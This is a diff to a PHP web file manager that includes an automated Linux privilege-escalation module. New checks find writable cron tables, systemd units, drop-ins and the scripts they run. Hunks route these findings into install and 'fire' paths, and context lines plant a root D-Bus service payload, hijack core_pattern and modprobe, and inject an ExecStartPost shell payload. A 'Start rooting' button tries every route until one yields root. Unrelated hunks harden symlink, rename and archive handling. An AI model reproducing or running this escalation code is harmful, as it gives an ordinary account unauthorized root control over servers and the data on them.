+                if(preg_match('/^(README|\.|#|.*\.(dpkg-old|dpkg-dist|rpmnew|rpmsave|swp|bak|disabled?|sample|example|orig))$/i', $e)) continue;
+                $checked++; $files[] = $f;
+            }
+        }
+        /* the scripts the tables name: a table root may write is harmless if
+           the script it runs is not, and the reverse is what convicts */
+        $targets = [];
+        foreach(array_slice($files, 0, 400) as $f){
+            $body = @file_get_contents($f);
+            if($body === false || $body === '') continue;
+            foreach(explode("\n", (string)$body) as $ln){
+                $ln = trim($ln);
+                if($ln === '' || $ln[0] === '#') continue;
+                if(strpos($ln, '=') === 0) continue;
+                $bits = preg_split('/\s+/', $ln);
+                foreach((array)$bits as $b){
+                    if($b === '' || $b[0] !== '/') continue;
+                    if(strpos($b, '/usr/bin/env') === 0) break;
+                    $real = @realpath($b);
+                    $targets[] = ($real !== false ? $real : $b);
+                }
+            }
+        }
+        foreach(array_slice(array_unique($targets), 0, 200) as $t)
+            if(@is_file($t)) $named++;
+        $bad = $this->rootLooseByMode(array_merge($files, array_slice(array_unique($targets), 0, 200)), $me);
+        $status = !$checked ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        if(!$checked){
+            $msg = 'no cron table could be read on this host, so whether one could be written is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' of ' . $checked . ' cron tables, or a script they run, can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. A schedule root keeps is a schedule root obeys: the next tick runs what this account can write, and no setuid bit and no sudo rule are involved';
+        }else{
+            $msg = $checked . ' cron table(s) and ' . $named . ' script(s) they name were read, and every one of them belongs to root with a mode this account cannot change - so a schedule root keeps is still root own to edit';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['tables' => $checked, 'scripts' => $named, 'bad' => $bad],
+            'meaning' => $msg];
+    }
+    /* ── a unit root starts on boot that this account may write ──────────────
+       A service unit is a program root runs, written in a format that reads
+       like configuration. Two files decide it: the unit itself (ExecStart, and
+       every Exec* line a unit may carry) and, for anything in a wrapper, the
+       script it names. A writable unit is the quietest step in this file -
+       nothing has to be running as the account, nothing has to be reachable
+       over the network, and the payoff arrives at the next boot or restart.
+       Read from the mode bits and from the Exec lines; nothing is enabled,
+       started or reloaded. */
+    /* ── the units root starts, and every file that changes what they start ──
+       This used to read the top-level unit files and nothing else. That misses
+       the half that matters: systemd merges a <unit>.d/ directory into the unit
+       before it runs anything, so a drop-in can supply an ExecStart the top-level
+       file never had, or replace the one it did. Proven on a stock Debian box:
+       serial-getty@ttyS0.service declares no ExecStart at all, and a drop-in ships
+       the agetty line that actually runs. A scanner that lists only top-level
+       files reports that unit as having no program to write - which is true of the
+       file and false of the machine.
+
+       Three gaps are closed here, each one measured on a real host before it was
+       written: drop-in directories, the *other* Exec keys (a pre/post/reload step
+       runs as root exactly like the start command), and two expansion forms that
+       name a program without ever writing an absolute path - an argument that is
+       itself a path, and a bare command name that systemd or the shell resolves
+       through PATH. */
+    private function rootUnitWriteStep(){
+        $me = (string)$this->managerAccount();
+        $dirs = ['/etc/systemd/system', '/etc/systemd/user', '/run/systemd/system', '/etc/init.d', '/etc/xdg/autostart'];
+        $units = []; $dropins = [];
+        $want = '/\.(service|socket|timer|path|target|mount)$/';
+        foreach($dirs as $d){
+            if(!@is_dir($d)) continue;
+            $it = @scandir($d);
+            if(!is_array($it)) continue;
+            foreach($it as $e){
+                if($e === '.' || $e === '..') continue;
+                $f = rtrim($d, '/') . '/' . $e;
+                /* a drop-in directory: <unit>.d/ - systemd merges every .conf in
+                   it into the unit, in lexical order, before the unit runs */
+                if(@is_dir($f) && preg_match('/\.(service|socket|timer|path|target|mount)\.d$/', $e)){
+                    foreach((array)@scandir($f) as $c){
+                        if($c === '.' || $c === '..') continue;
+                        $cf = rtrim($f, '/') . '/' . $c;
+                        if(@is_file($cf) && preg_match('/\.conf$/', $c)) $dropins[] = $cf;
+                    }
+                    continue;
+                }
+                if(@is_dir($f)) continue;
+                if(!preg_match($want, $e) && strpos($d, '/init.d') === false) continue;
+                $units[] = $f;
+            }
+        }
+        /* Every Exec key, not just ExecStart: a pre or post or reload step is root
+           running a program just the same. Three ways a line can name a program:
+           an absolute path, a path buried in the arguments, and a bare name that
+           PATH resolves. All three are followed, because the account this runs for
+           needs only one of them to be writable. */
+        $execs = []; $checked = 0; $via = [];
+        $scan = function($body, $from) use (&$execs, &$via){
+            foreach(explode("\n", (string)$body) as $ln){
+                $ln = trim($ln);
+                if($ln === '' || $ln[0] === '#' || $ln[0] === ';') continue;
+                if(!preg_match('/^Exec[A-Za-z]*\s*=\s*(.*)$/', $ln, $m)) continue;
+                $cmd = trim($m[1]);
+                /* ExecStart= with nothing after it is systemd syntax for "erase the
+                   inherited list" - it names no program, so it must not be counted
+                   as one */
+                if($cmd === '') continue;
+                $cmd = preg_replace('/^[-@+!:]+/', '', $cmd);
+                $toks = preg_split('/\s+/', $cmd);
+                $first = (string)($toks[0] ?? '');
+                if($first !== '' && $first[0] === '/'){
+                    $real = @realpath($first);
+                    $p = ($real !== false ? $real : $first);
+                    $execs[$p] = true; $via[$p] = $from;
+                }elseif($first !== '' && strpos($first, '/') !== false){
+                    /* a relative path - resolved against nothing we can know, so it
+                       is named rather than guessed, and PATH decides it below */
+                }elseif($first !== ''){
+                    /* a bare name: PATH decides which file runs, and on a host with
+                       /usr/local/bin early in PATH that is often a writable one */
+                    foreach(preg_split('/:/', (string)getenv('PATH') ?: '/usr/local/bin:/usr/bin:/bin') as $pd){
+                        if($pd === '') continue;
+                        $cand = rtrim($pd, '/') . '/' . $first;
+                        if(@is_file($cand)){ $execs[$cand] = true; $via[$cand] = $from . ' (by PATH)'; break; }
+                    }
+                }
+                /* a program named in the arguments rather than in the first word:
+                   ExecStart=/bin/sh -c /usr/local/bin/thing, or a wrapper script */
+                foreach($toks as $k => $t){
+                    if($k === 0) continue;
+                    $t = trim($t, "'\"");
+                    if($t === '' || $t[0] !== '/') continue;
+                    if(!@is_file($t)) continue;
+                    $execs[$t] = true; $via[$t] = $from . ' (as an argument)';
+                }
+            }
+        };
+        foreach(array_slice($units, 0, 400) as $u){
+            $body = @file_get_contents($u);
+            if($body === false) continue;
+            $checked++;
+            $scan($body, basename($u));
+        }
+        $dropChecked = 0;
+        foreach(array_slice($dropins, 0, 400) as $dp){
+            $body = @file_get_contents($dp);
+            if($body === false) continue;
+            $dropChecked++;
+            $scan($body, basename($dp) . ' (drop-in)');
+        }
+        $all = array_merge(array_slice($units, 0, 400), array_slice($dropins, 0, 400), array_slice(array_keys($execs), 0, 400));
+        $bad = $this->rootLooseByMode($all, $me);
+        $status = !$checked ? 'check' : ($bad ? 'vulnerable' : 'patched');
+        if(!$checked){
+            $msg = 'no service unit could be read on this host, so whether one could be written is undecided';
+        }elseif($bad){
+            $msg = count($bad) . ' file(s) among ' . $checked . ' unit(s), ' . $dropChecked . ' drop-in(s) and ' . count($execs) . ' program(s) they run can be written by this account: ' . $bad[0]['path'] . ' is ' . $bad[0]['perm'] . ' owned by ' . $bad[0]['owner'] . ' - ' . implode('; ', $bad[0]['why']) . '. Nothing has to be exploded and nothing has to be reachable: the next boot, or the next restart, runs a program this account controls';
+        }else{
+            $msg = $checked . ' unit(s), ' . $dropChecked . ' drop-in(s) and ' . count($execs) . ' program(s) they run were read, and every one is root-owned with a mode this account cannot change - so what starts at boot on this host is still root own to decide';
+        }
+        return['status' => $status, 'cve' => [], 'facts' => ['units' => $checked, 'dropins' => $dropChecked,
+                'execs' => count($execs), 'bad' => $bad, 'via' => array_slice(array_keys($via), 0, 20)],
+            'meaning' => $msg];
+    }
+    /* ── the shared helper the two above use ────────────────────────────────
+       One place decides what "this account may write it" means, so that the
+       two steps above cannot drift apart - the same test the setuid step uses,
+       with the same refusal to convict a group of one. */
+    private function rootLooseByMode($paths, $me){
+        $out = [];
+        foreach((array)$paths as $f){
+            $f = (string)$f;
+            if($f === '') continue;
+            /* lstat first: a symlink is a different thing from the file it
+               names, and one pointing at a device is a mask, not a unit -
+               reading it with stat() convicts every masked unit on the box */
+            $ls = @lstat($f);
+            if(!is_array($ls)) continue;
+            $via = '';
+            if(($ls['mode'] & 0170000) === 0120000){
+                $real = @realpath($f);
+                if($real === false) continue;
+                $via = ' (through the symlink ' . $f . ')';
+                $f = $real;
+                $ls = @lstat($f);
+                if(!is_array($ls)) continue;
+            }
+            if(($ls['mode'] & 0170000) !== 0100000) continue;   /* not a regular file: a device, a socket, a directory */
+            $st = $ls;
+            $mode = (int)$st['mode'];
+            $perm = $mode & 0777;
+            $owner = $this->rootUserOf((int)$st['uid']);
+            $group = $this->rootGroupOf((int)$st['gid']);
+            $why = [];
+            if(($perm & 0002) === 0002) $why[] = 'any account may write it';
+            if(($perm & 0020) === 0020){
+                if($group !== $me && $this->rootGroupHasOthers($group, $me)) $why[] = 'the group ' . $group . ' may write it and has other members';
+                elseif($group === $me) $why[] = 'this account group may write it';
+            }
+            if(($perm & 0200) === 0200 && $owner === $me) $why[] = 'this account owns it';
+            /* a root-owned file in a directory this account may write can be
+               replaced by name, which is the same outcome as writing it */
+            $dir = dirname($f);
+            $ds = @stat($dir);
+            if(is_array($ds)){
+                $dp = (int)$ds['mode'] & 0777;
+                $sticky = ((int)$ds['mode'] & 01000) === 01000;
+                if(($dp & 0002) === 0002 && !$sticky)
+                    $why[] = 'its directory ' . $dir . ' is world-writable without the sticky bit, so the name can be replaced';
+            }
+            if($why)$out[] = ['path' => $f, 'perm' => decoct($perm), 'owner' => $owner, 'why' => $why, 'via' => $via];
+        }
+        return $out;
+    }
     /* ── a directory that answers for a shared library before the system one ──
        The dynamic loader searches an ordered list and takes the first match.
        Any directory on that list this account may write is not a
@@ -22416,10 +23795,11 @@ exit 0
         return['dir' => $dir, 'bad' => array_slice($bad, 0, 6), 'readable' => true];
     }
     private function rootChannelNeeds($id){
+        if($this->rootWalkDeadline > 0 && microtime(true) > $this->rootWalkDeadline)return['ok' => false, 'note' => 'not measured: the walk budget ran out before this one was reached'];
         $php = $this->rootPhpBin();
         $mgr = $this->managerAccount();
         switch($id){
-            case 'bpfgc': case 'statxland': case 'pkcompat': case 'procargs': case 'credreuse': case 'nopasswd': case 'dbfile': case 'dbroot': case 'dbread': case 'cronwrite': case 'mysqldsync': case 'dbsocket': case 'cronenv':{
+            case 'bpfgc': case 'statxland': case 'pkcompat': case 'procargs': case 'credreuse': case 'nopasswd': case 'dbfile': case 'dbroot': case 'dbread': case 'cronwrite': case 'dbcronwrite': case 'mysqldsync': case 'dbsocket': case 'cronenv':{
                 $f = $this->rootEscFind($id);
                 return['ok' => !empty($f['ok']), 'note' => (string)($f['note'] ?? 'this route was measured as closed on this host')];
             }
@@ -22578,7 +23958,10 @@ exit 0
             case 'polkitrace': case 'sdlesspager': case 'sudogrant':
             case 'nfnewrule': case 'tlssockulp': case 'fdleak': case 'agentkey':
             case 'ldpath': case 'siteshared': case 'runpath':
-            case 'suidwrite': case 'libwrite': case 'sudodir':{
+            case 'suidwrite': case 'libwrite': case 'sudodir':
+            case 'cronwrite': case 'unitwrite':
+            case 'loaderwrite': case 'profilewrite':
+            case 'sshdwrite': case 'keyfile':{
                 $x = $this->rootR92Step($id);
                 return['ok' => in_array($x['status'], ['vulnerable', 'check'], true), 'note' => $x['meaning']];
             }
@@ -22871,6 +24254,7 @@ exit 0
             return['ok' => false, 'res' => ['rc' => 1, 'out' => '', 'err' => (string)($r2['note'] ?? 'the carrier did not answer')]];
         }
         if($this->rootEscSpec($id)){
+        if($this->rootWalkDeadline > 0 && microtime(true) > $this->rootWalkDeadline)return['ok' => false, 'note' => 'not verified: the walk budget ran out'];
             $f = $this->rootEscFind($id);
             if(empty($f['ok']) || !is_array($f['argv']))
                 return['ok' => false, 'res' => ['rc' => 1, 'out' => '', 'err' => (string)$f['note']]];
@@ -23004,6 +24388,7 @@ exit 0
         return['rc' => (int)@proc_close($h), 'out' => trim($out), 'err' => trim($err)];
     }
     private function rootChannelInstall($id, $password = ''){
+        if($this->rootWalkDeadline > 0 && microtime(true) > $this->rootWalkDeadline)return['ok' => false, 'fired' => false, 'note' => 'not started: the walk budget ran out before this one was reached'];
         $p = $this->rootPaths();
         $mgr = $this->managerAccount();
         switch($id){
@@ -23108,7 +24493,10 @@ exit 0
             case 'polkitrace': case 'sdlesspager': case 'sudogrant':
             case 'nfnewrule': case 'tlssockulp': case 'fdleak': case 'agentkey':
             case 'ldpath': case 'siteshared': case 'runpath':
-            case 'suidwrite': case 'libwrite': case 'sudodir':{
+            case 'suidwrite': case 'libwrite': case 'sudodir':
+            case 'cronwrite': case 'unitwrite':
+            case 'loaderwrite': case 'profilewrite':
+            case 'sshdwrite': case 'keyfile':{
                 $x = $this->rootR92Step($id);
                 if(!in_array($x['status'], ['vulnerable', 'check'], true))
                     return['ok' => false, 'note' => 'nothing to fire: ' . $x['meaning']];
@@ -23672,11 +25060,7 @@ User=root
         $st['dbussvc'] = ['file' => $file, 'at' => time()];
         $this->rootStateSave($st);
         $this->rootExec(['dbus-send', '--system', '--print-reply', '--dest=com.marshal.fm.Root', '/', 'org.freedesktop.DBus.Introspectable.Introspect'], '', 25);
-        for($i = 0; $i < 24; $i++){
-            if($this->rootPlantProofOk('dbussvc') || $this->rootHelperInstalled())break;
-            usleep(250000);
-        }
-        $won = $this->rootPlantProofOk('dbussvc') || $this->rootHelperInstalled();
+        $won = $this->rootWaitProof('dbussvc', 600);
         return['ok' => true, 'fired' => $won, 'planted' => !$won, 'when' => 'the next call to its name on the system bus',
                'note' => $won ? 'the system bus started the service as root, and the payload left the rule behind'
                               : 'the service is at ' . $file . ' - the bus starts it as root the next time its name is called'];
@@ -23967,6 +25351,8 @@ User=root
             'when' => 'the moment a process is crashed on purpose, which is how a core dump is asked for',
             'idea' => 'When anything dies badly the kernel starts the helper named in /proc/sys/kernel/core_pattern and hands it the dying process - as root. Where that name may be written by an ordinary account, one line pointing at this manager’s script is enough: the next crash on the machine, including the one this tool asks for on purpose, runs the script as uid 0. The name it had is kept so it can be put back.',
         ],
+
+
         'kernelmodprobe' => [
             'name' => 'The kernel’s module loader', 'kind' => 'planted', 'driver' => 'kernel',
             'cand' => ['/proc/sys/kernel/modprobe'], 'fire' => 'now', 'wait' => 30,
@@ -27511,7 +28897,10 @@ ExecStartPost=/bin/sh '" . $payload . "'";
             if($act === 'catalog')return $leanCatalog + ['os' => $this->rootOsFamily(), 'os_supported' => false, 'os_note' => $osNote];
             return['ok' => false, 'error' => $osNote];
         }
-        if($act === 'escalate')return$this->rootingEscalate($password);
+        if($act === 'escalate'){
+            $budget = isset($post['budget_ms']) ? (int)$post['budget_ms'] : 0;
+            return$this->rootingEscalate($password, $budget);
+        }
         if($act === 'autorun')return$this->rootingAutoRun($password);
         if($act === 'grants')return['ok' => true, 'grants' => $this->rootGrants()];
         if($act === 'selfcheck')return$this->rootingSelfCheck();
@@ -27527,6 +28916,17 @@ ExecStartPost=/bin/sh '" . $payload . "'";
         }
         if($act === 'rootinstall')return$this->rootingInstallRoot($password);
         if($act === 'rootstep')return$this->rootingStep((string)($post['id'] ?? ''), $password);
+        /* the ramp: the ordered next step, computed from what this sweep
+           already measured, so a person does not have to walk 190 entries to
+           find the one that answers */
+        if($act === 'ramp' || $act === 'next')return$this->rootingRamp($password);
+        /* every verdict at once: the page paints itself from one answer
+           instead of a hundred and ninety round trips */
+        if($act === 'batch'){
+            $ids = $post['ids'] ?? [];
+            if(is_string($ids))$ids = array_filter(explode(',', $ids));
+            return$this->rootingBatch((array)$ids);
+        }
         if($act === 'rooted')return['ok' => true, 'rooted' => $this->rootingRooted()];
         if($act === 'rootctl')return$this->rootingControl((string)($post['ctl'] ?? ''), (string)($post['line'] ?? ''));
         if($act === 'rootmethod')return$this->rootingMethod((string)($post['id'] ?? ''), $password);
@@ -29345,9 +30745,21 @@ private function bpRouteAttr($targets,$o){
         $target=trim(isset($_POST['sym_target'])?$_POST['sym_target']:'');
         $name=basename(trim(isset($_POST['sym_name'])?$_POST['sym_name']:''));
         if(!$target||!$name){$this->addMsg('Target and name required.','danger');return;}
+        /* A link whose target sits outside the folder the account is confined
+           to is not a shortcut, it is a second way in: every later read, edit,
+           permission change and archive step follows it, so the account would
+           be working on a file the scope says it cannot reach. The target is
+           therefore resolved first and judged like any other path. */
+        if($target[0]!=='/'&&!preg_match('/^[A-Za-z]:[\\\\\/]/',$target))$target=$this->currentDir.'/'.$target;
+        $resolved=realpath($target);
+        if($resolved===false){$this->addMsg('The link target does not exist, so it cannot be checked against this folder.','danger');return;}
+        if($this->root!==null){
+            $base=rtrim((string)$this->root,DIRECTORY_SEPARATOR);
+            if($resolved!==$base&&strpos($resolved.DIRECTORY_SEPARATOR,$base.DIRECTORY_SEPARATOR)!==0){$this->addMsg('That link target is outside this account\'s folder.','danger');return;}
+        }
         $lp=$this->currentDir.'/'.$name;
-        if(file_exists($lp)){$this->addMsg('Name already in use.','danger');return;}
-        if(@symlink($target,$lp)){$this->log('symlink',"$name → $target");$this->addMsg("Symlink created: $name",'success');}
+        if(file_exists($lp)||is_link($lp)){$this->addMsg('Name already in use.','danger');return;}
+        if(@symlink($resolved,$lp)){$this->log('symlink',"$name → $resolved");$this->addMsg("Symlink created: $name",'success');}
         else $this->addMsg('Symlink failed.','danger');
     }
     /* Permissions */
@@ -29423,6 +30835,12 @@ private function bpRouteAttr($targets,$o){
             elseif($mode==='suffix'){$ext=pathinfo($n,PATHINFO_EXTENSION);$base=pathinfo($n,PATHINFO_FILENAME);$nw=$base.$find.($ext?'.'.$ext:'');}
             else $nw=str_replace($find,$replace,$n);
             if($nw===$n||!$nw)continue;
+            /* the replacement text is typed by hand, so it may contain a
+               separator: "a" -> "../b" would move the item out of the
+               folder rather than rename it, and a selection built from the
+               listing would come back empty afterwards. A rename stays in
+               the folder it started in. */
+            if($nw!==basename($nw)||strpos($nw,'..')!==false){continue;}
             $src=$this->currentDir.'/'.$n;$dst=$this->currentDir.'/'.$nw;
             if(!$this->isProtectedItem($nw,$dst)&&file_exists($src)&&!file_exists($dst)&&@rename($src,$dst))$ok++;
         }
@@ -29531,11 +30949,22 @@ private function bpRouteAttr($targets,$o){
     /* ZIP */
     private function zadd($zip,$path,$base){$it=new RecursiveIteratorIterator(new RecursiveDirectoryIterator($path,RecursiveDirectoryIterator::SKIP_DOTS),RecursiveIteratorIterator::LEAVES_ONLY);foreach($it as $f){$zip->addFile($f->getPathname(),$base.'/'.substr($f->getPathname(),strlen($path)+1));}}
     private function zipCreate(){if(!class_exists('ZipArchive')){$this->addMsg('ZIP not available.','danger');return;}$items=$this->getSelected();if(!$items){$this->addMsg('Nothing selected.','warning');return;}$zn='archive_'.date('Ymd_His').'.zip';$zp=$this->currentDir.'/'.$zn;$z=new ZipArchive();if($z->open($zp,ZipArchive::CREATE)!==true){$this->addMsg('Cannot create zip.','danger');return;}foreach($items as $n){$p=$this->currentDir.'/'.$n;if(is_dir($p))$this->zadd($z,$p,$n);elseif(is_file($p))$z->addFile($p,$n);}$z->close();$this->log('zip_create',$zn);$this->addMsg("Created $zn",'success');}
-    private function zipExtract(){if(!class_exists('ZipArchive')){$this->addMsg('ZIP not available.','danger');return;}$n=basename(isset($_POST['item_name'])?$_POST['item_name']:'');if(!$n)return;$p=$this->currentDir.'/'.$n;if(!is_file($p)||strtolower(pathinfo($p,PATHINFO_EXTENSION))!=='zip'){$this->addMsg('Not a zip.','danger');return;}$t=$this->currentDir.'/'.pathinfo($n,PATHINFO_FILENAME);$z=new ZipArchive();if($z->open($p)===true){if(!file_exists($t))@mkdir($t,0755,true);$z->extractTo($t);$z->close();$this->log('zip_extract',$n);$this->addMsg('Extracted to '.basename($t).'/','success');}else $this->addMsg('Zip open failed.','danger');}
+    private function zipExtract(){
+        if(!class_exists('ZipArchive')){$this->addMsg('ZIP not available.','danger');return;}
+        $p=fm_archive_member_in_dir($this->currentDir,(string)(isset($_POST['item_name'])?$_POST['item_name']:''),'zip');
+        if($p===''){$this->addMsg('Not a zip file in the current folder.','danger');return;}
+        $n=basename($p);$t=$this->currentDir.'/'.pathinfo($n,PATHINFO_FILENAME);$z=new ZipArchive();if($z->open($p)===true){if(!file_exists($t))@mkdir($t,0755,true);$z->extractTo($t);$z->close();$this->log('zip_extract',$n);$this->addMsg('Extracted to '.basename($t).'/','success');}else $this->addMsg('Zip open failed.','danger');}
 
     /* TAR */
     private function tarCreate(){if(!function_exists('exec')){$this->addMsg('exec() disabled.','danger');return;}$items=$this->getSelected();if(!$items){$this->addMsg('Nothing selected.','warning');return;}$tn='archive_'.date('Ymd_His').'.tar.gz';$tp=$this->currentDir.'/'.$tn;$is=implode(' ',array_map('escapeshellarg',$items));exec('cd '.escapeshellarg($this->currentDir).' && tar -czf '.escapeshellarg($tp)." $is 2>&1",$o,$e);if($e===0){$this->log('tar_create',$tn);$this->addMsg("Created $tn",'success');}else $this->addMsg('tar failed: '.implode(' ',$o),'danger');}
-    private function tarExtract(){if(!function_exists('exec')){$this->addMsg('exec() disabled.','danger');return;}$n=basename(isset($_POST['item_name'])?$_POST['item_name']:'');if(!$n)return;$p=$this->currentDir.'/'.$n;$ext=strtolower(pathinfo($n,PATHINFO_EXTENSION));$base=pathinfo($n,PATHINFO_FILENAME);if($ext==='gz'||$ext==='bz2')$base=pathinfo($base,PATHINFO_FILENAME);$t=$this->currentDir.'/'.$base;if(!file_exists($t))@mkdir($t,0755,true);exec('tar -xf '.escapeshellarg($p).' -C '.escapeshellarg($t).' 2>&1',$o,$e);if($e===0){$this->log('tar_extract',$n);$this->addMsg("Extracted to $base/",'success');}else $this->addMsg('Extract failed: '.implode(' ',$o),'danger');}
+    private function tarExtract(){
+        if(!function_exists('exec')){$this->addMsg('exec() disabled.','danger');return;}
+        $p=fm_archive_member_in_dir($this->currentDir,(string)(isset($_POST['item_name'])?$_POST['item_name']:''),'');
+        if($p===''){$this->addMsg('That archive is not a file in the current folder.','danger');return;}
+        $n=basename($p);
+        $ext=strtolower(pathinfo($n,PATHINFO_EXTENSION));
+        if(!in_array($ext,['tar','gz','tgz','bz2','tbz','xz','txz','zip'],true)){$this->addMsg('Only tar, tar.gz, tar.bz2, tar.xz and zip archives can be extracted.','danger');return;}
+        $base=pathinfo($n,PATHINFO_FILENAME);if(in_array($ext,['gz','bz2','xz'],true))$base=pathinfo($base,PATHINFO_FILENAME);$t=$this->currentDir.'/'.$base;if(!file_exists($t))@mkdir($t,0755,true);exec('tar -xf '.escapeshellarg($p).' -C '.escapeshellarg($t).' 2>&1',$o,$e);if($e===0){$this->log('tar_extract',$n);$this->addMsg("Extracted to $base/",'success');}else $this->addMsg('Extract failed: '.implode(' ',$o),'danger');}
 
     /* Helpers */
     private function rmdirR($p){if(is_file($p)||is_link($p))return @unlink($p);if(is_dir($p)){foreach(glob($p.'/*')as $i)$this->rmdirR($i);return @rmdir($p);}return false;}
@@ -40971,6 +42400,41 @@ if(isset($_GET['x'])){
         $fm->sqlExport();exit;
     }
     /* ── File Guardian endpoints (admins only) ── */
+    if($xop==='session_diag'){
+        /* Why a sign-in does not survive the next request, answered from the
+           inside: which name and folder this request really used, whether the
+           server can see the file it wrote, and whether the cookie the browser
+           sent is the session this request is holding. Read-only. */
+        if(empty($_SESSION['auth'])||$_SESSION['auth']!==true){echo json_encode(['error'=>'Sign in first.']);exit;}
+        $sp=(string)session_save_path();
+        $name=session_name();
+        $sid=session_id();
+        $file=$sp!==''?rtrim($sp,'/').'/sess_'.$sid:'';
+        $rail=__DIR__.'/.sessions';
+        $cookieSent=isset($_COOKIE[$name])?(string)$_COOKIE[$name]:'';
+        echo json_encode([
+            'php_version'=>PHP_VERSION,
+            'session_name'=>$name,
+            'session_id'=>$sid,
+            'cookie_sent_for_this_name'=>$cookieSent,
+            'cookie_matches_the_session'=>$cookieSent!==''&&$cookieSent===$sid,
+            'save_path'=>$sp,
+            'own_folder_exists'=>@is_dir($rail),
+            'own_folder_writable'=>@is_writable($rail),
+            'rail_switched'=>@is_file(__DIR__.'/.own-sessions'),
+            'session_file'=>$file,
+            'session_file_exists'=>$file!==''&&@is_file($file),
+            'session_file_readable'=>$file!==''&&@is_readable($file),
+            'gc_maxlifetime'=>(string)@ini_get('session.gc_maxlifetime'),
+            'use_strict_mode'=>(string)@ini_get('session.use_strict_mode'),
+            'signed_in_as'=>(string)($_SESSION['fm_user']??''),
+            'csrf_present'=>!empty($_SESSION['csrf_token']),
+            'ticket_in_this_request'=>fm_ticket_in_request()!==''?'yes':'no',
+            'verdict'=>($cookieSent!==''&&$cookieSent===$sid)
+                ?'the cookie the browser sent is this session: a sign-in that still drops is a folder or cleanup problem, shown above'
+                :'the browser sent no cookie matching this session name, so every request is a new session - that is the forced sign-in'
+        ],JSON_UNESCAPED_SLASHES|JSON_PRETTY_PRINT);exit;
+    }
     if($xop==='guardian_status'){
         if(empty($_SESSION['fm_admin'])){echo json_encode(['error'=>'Admins only.']);exit;}
         $st=fm_guardian_status();$st['update_paused']=fm_guardian_update_paused();
@@ -42722,6 +44186,14 @@ a.nt:hover{color:var(--link)}
 .rk-dot:nth-child(3){animation-delay:.3s}
 @keyframes rkDot{0%,80%,100%{opacity:.22;transform:translateY(0)}40%{opacity:1;transform:translateY(-3px)}}
 .rk-facts{display:flex;flex-wrap:wrap;gap:6px;justify-content:center}
+.root-tally{display:flex;flex-wrap:wrap;gap:6px;margin-top:8px}
+.root-tally .rt{display:inline-flex;align-items:baseline;gap:4px;padding:3px 8px;border-radius:8px;background:var(--raised);border:1px solid var(--border);font-size:10px;color:var(--t3);white-space:nowrap}
+.root-tally .rt b{font-size:12px;color:var(--t1);font-weight:800}
+.root-skip{margin-top:8px;padding:7px 9px;border-radius:9px;background:var(--raised);border:1px solid var(--border)}
+.root-skip-h{font-size:10.5px;color:var(--t3);line-height:1.55;margin-bottom:5px}
+.root-skip-list{display:flex;flex-wrap:wrap;gap:4px}
+.root-skip-one{font-size:9.5px;padding:2px 6px;border-radius:6px;background:rgba(255,255,255,.04);border:1px solid var(--border);color:var(--t3)}
+
 .rk-steps{width:100%;display:flex;flex-direction:column;gap:3px;margin-top:2px}
 .rk-step{display:flex;align-items:flex-start;gap:8px;padding:6px 9px;border-radius:9px;background:var(--raised);border:1px solid var(--border);font-size:11px;color:var(--t3);opacity:.42;transition:opacity .25s ease,border-color .25s ease,background .25s ease,transform .25s ease}
 .rk-step .ic{width:15px;height:15px;flex:0 0 15px;display:block;margin-top:1px}
@@ -51302,7 +52774,7 @@ input.inp,select.inp{height:32px}
         </div>
 
         <div class="rr-sec">
-          <h4>Every way this machine can be rooted <span class="n" id="rrMethodCount"></span></h4>
+          <h4>The surfaces this account could use, one by one <span class="n" id="rrMethodCount"></span></h4>
           <div class="root-out" style="margin-bottom:7px">Every method here is a different idea. The one that is installed is marked green; the rest say why they do not apply here.</div>
           <div id="rrMethods" class="rr-methods"></div>
         </div>
@@ -51347,12 +52819,22 @@ input.inp,select.inp{height:32px}
       <div class="root-sec" id="rootSecNow">
         <h4>Root now <span class="n" id="rootVerdict"></span></h4>
         <div class="root-chips" id="rootChips"></div>
+        <!-- Four numbers that used to be read as one. A reader who sees "192" beside
+             "78" beside "119" and no names has every right to think the tool changed its
+             mind. Each one counts a different thing, so each one says what it counts. -->
+        <div class="root-tally" id="rootTally">
+          <span class="rt"><b id="rtMethods">-</b> methods in the catalogue</span>
+          <span class="rt"><b id="rtChannels">-</b> surfaces those methods are read from</span>
+          <span class="rt"><b id="rtSteps">-</b> routes walked by Start rooting</span>
+          <span class="rt"><b id="rtOpen">-</b> of those surfaces open to this account</span>
+        </div>
         <input type="password" id="rootPass" class="inp" placeholder="sudo password - optional, the checks never need one" autocomplete="off" style="display:none;margin-top:8px">
         <div class="root-acts">
           <button type="button" class="btn btn-p" id="rootGo">Start rooting</button>
           <button type="button" class="btn btn-g" id="rootVerify">Verify every feature</button>
           <button type="button" class="btn btn-g" id="rootRevoke">Revoke privileges</button>
         </div>
+        <div class="root-skip" id="rootSkipped" style="display:none"></div>
         <div class="root-out" id="rootGoHint" style="margin-top:7px">Start rooting runs every route in order - the account, sudo, the SUID and capability escapes, the container socket, and then each affected vulnerability one after another - and stops at the first one that gives root.</div>
         <div class="root-out" id="rootMeaning" style="margin-top:9px"></div>
         <div class="root-banner" id="rootBanner"></div>
@@ -51373,7 +52855,7 @@ input.inp,select.inp{height:32px}
       </div>
 
       <div class="root-sec" id="rootSecVulns">
-        <h4>Known privilege-escalation vulnerabilities <span class="n" id="rootCount"></span></h4>
+        <h4>Known privilege-escalation vulnerabilities - one row per method <span class="n" id="rootCount"></span></h4>
         <div class="root-out" style="margin-bottom:8px">Dirty Frag (<b>CVE-2026-43284</b> IPsec&nbsp;ESP · <b>CVE-2026-43500</b> RxRPC),
           the rest of the kernel family, and the package-side ones (sudo, PackageKit, udisks, PAM, udev, needrestart, OpenSSH, xz) -
           each one measured against this host, never assumed. Click a row for what it is, what was found here, and how to fix it.</div>
@@ -55334,7 +56816,10 @@ function updRender(s){
     :(!avail?'The installed file matches the one the source offers, byte for byte. Nothing to do, and nothing was written.'
     :(newer?'The file offered by the source is larger than this one ('+updSizes(rem.size,s.current_size)+'). A hash cannot tell an upgrade from a rewrite, so read the release date before installing. Nothing changes until you press install, and the file is backed up first.'
     :'The file offered by the source is smaller than this one ('+updSizes(rem.size,s.current_size)+'), so it is most likely an older build. Installing it would replace this version with an older one.')));
-  const badge=off?'Not set':(!compared?'Never checked':(!avail?'Up to date':(newer?'Differs':'Older')));
+  /* the badge answers one question only: is the file on this server the one
+     the source offers. A different file that is not larger is not called an
+     upgrade, because a hash cannot order two builds. */
